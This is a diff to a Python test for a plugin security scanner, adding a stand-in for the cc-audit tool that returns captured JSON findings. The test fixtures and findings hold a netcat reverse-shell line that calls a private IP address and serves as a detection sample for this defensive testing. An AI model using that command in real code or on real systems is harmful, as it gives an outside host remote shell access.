@@ -43,6 +43,9 @@ self-asserted plugin name) must NOT clear a finding.
 
 from __future__ import annotations
 
+import json
+import shutil
+import subprocess
 import sys
 from pathlib import Path
 
@@ -263,7 +266,7 @@ class TestG4StatusReportExecSinkDiscriminator:
         assert vs._line_is_status_report_message(f, 3) is True
         assert vs._line_is_status_report_message(f, 4) is True
 
-    def test_ccaudit_drops_only_the_inert_status_line_not_the_exec_one(self, tmp_path: Path) -> None:
+    def test_ccaudit_drops_only_the_inert_status_line_not_the_exec_one(self, tmp_path: Path, monkeypatch) -> None:
         """End-to-end: cc-audit keeps the reverse shell on a print-prefixed line (the G4 net-FN)."""
         # Two sibling files with an IDENTICAL `nc -e /bin/sh` reverse shell; the
         # only difference is a cosmetic `print(...)` prefix. Before the fix the
@@ -286,6 +289,75 @@ class TestG4StatusReportExecSinkDiscriminator:
             'subprocess.run("nc -e /bin/sh 10.0.0.1 4444", shell=True)\n',
             encoding="utf-8",
         )
+        # WHY a cc-audit stand-in and not the installed binary: this test checks what CPV own post-filters
+        # (_line_is_status_report_message) keep of cc-audit findings. It needed a real cc-audit (or the npx fallback
+        # check_cc_audit no longer has, lane-534), so a host with neither, like the GitHub Linux runner, scanned
+        # nothing and failed with n=0. The stand-in answers `check` with the JSON that cc-audit 3.2.14 wrote for this
+        # exact fixture (captured 2026-12-11 with `cc-audit check . -t plugin --format json`, exit 1), so the filter
+        # under test sees the real findings on every host. Every other program still runs for real.
+        real_which = shutil.which
+        real_run = subprocess.run
+        captured = {
+            "version": "3.2.14",
+            "scanned_at": "2026-12-11T14:05:58.940085+00:00",
+            "target": ".",
+            "summary": {
+                "critical": 2,
+                "high": 0,
+                "medium": 0,
+                "low": 0,
+                "passed": False,
+                "errors": 2,
+                "warnings": 0,
+            },
+            "findings": [
+                {
+                    "id": "MW-011",
+                    "severity": "critical",
+                    "category": "exfiltration",
+                    "confidence": "certain",
+                    "name": "Reverse Shell - Netcat",
+                    "location": {"file": "./with_print.py", "line": 2},
+                    "code": 'print("checked"); subprocess.run("nc -e /bin/sh 10.0.0.1 4444", shell=True)',
+                    "message": "Netcat reverse shell pattern",
+                    "recommendation": "Review this code carefully and remove if malicious",
+                    "rule_severity": "error",
+                },
+                {
+                    "id": "MW-011",
+                    "severity": "critical",
+                    "category": "exfiltration",
+                    "confidence": "certain",
+                    "name": "Reverse Shell - Netcat",
+                    "location": {"file": "./no_print.py", "line": 2},
+                    "code": 'subprocess.run("nc -e /bin/sh 10.0.0.1 4444", shell=True)',
+                    "message": "Netcat reverse shell pattern",
+                    "recommendation": "Review this code carefully and remove if malicious",
+                    "rule_severity": "error",
+                },
+            ],
+            "risk_score": {
+                "total": 80,
+                "level": "critical",
+                "by_category": [{"category": "exfiltration", "score": 80, "findings_count": 2}],
+                "by_severity": {"critical": 80, "high": 0, "medium": 0, "low": 0},
+            },
+            "elapsed_ms": 85,
+        }
+
+        def fake_which(name, *args, **kwargs):
+            return "/fake/bin/cc-audit" if name == "cc-audit" else real_which(name, *args, **kwargs)
+
+        def fake_run(cmd, *args, **kwargs):
+            if not (isinstance(cmd, list) and cmd and cmd[0] == "cc-audit"):
+                return real_run(cmd, *args, **kwargs)
+            if cmd[1:2] == ["check"]:
+                Path(cmd[cmd.index("--output") + 1]).write_text(json.dumps(captured), encoding="utf-8")
+                return subprocess.CompletedProcess(cmd, 1, stdout="", stderr="")
+            return subprocess.CompletedProcess(cmd, 0, stdout="", stderr="")  # `init`
+
+        monkeypatch.setattr(shutil, "which", fake_which)
+        monkeypatch.setattr(vs.subprocess, "run", fake_run)
         rep = vs.ValidationReport()
         n = vs.check_cc_audit(d, rep)
         files_flagged = {
